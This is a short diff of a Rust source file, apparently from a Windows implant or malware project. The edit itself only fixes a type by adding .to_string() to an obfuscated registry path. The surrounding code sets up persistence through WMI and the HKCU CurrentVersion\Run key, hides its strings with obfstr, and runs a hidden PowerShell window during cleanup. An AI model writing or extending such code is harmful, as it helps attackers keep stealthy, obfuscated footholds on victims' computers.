@@ -61,7 +61,7 @@ pub fn setup_wmi_persistence(name: &str) {
 pub fn setup_run_key(name: &str) {
     let exe = std::env::current_exe().unwrap_or_default();
     let path_str = exe.to_str().unwrap_or_default();
-    let subkey = obfstr!("Software\\Microsoft\\Windows\\CurrentVersion\\Run");
+    let subkey = obfstr!("Software\\Microsoft\\Windows\\CurrentVersion\\Run").to_string();
     let subkey_w: Vec<u16> = subkey.encode_utf16().chain(std::iter::once(0)).collect();
     let valname_w: Vec<u16> = name.encode_utf16().chain(std::iter::once(0)).collect();
     let value_w: Vec<u16> = path_str.encode_utf16().chain(std::iter::once(0)).collect();
@@ -102,7 +102,7 @@ pub fn cleanup_all(name: &str) {
         .args([obfstr!("-NoProfile"), obfstr!("-WindowStyle"), obfstr!("Hidden"), obfstr!("-Command"), &ps_script])
         .output();
 
-    let subkey = obfstr!("Software\\Microsoft\\Windows\\CurrentVersion\\Run");
+    let subkey = obfstr!("Software\\Microsoft\\Windows\\CurrentVersion\\Run").to_string();
     let subkey_w: Vec<u16> = subkey.encode_utf16().chain(std::iter::once(0)).collect();
     let valname_w: Vec<u16> = name.encode_utf16().chain(std::iter::once(0)).collect();
     unsafe {
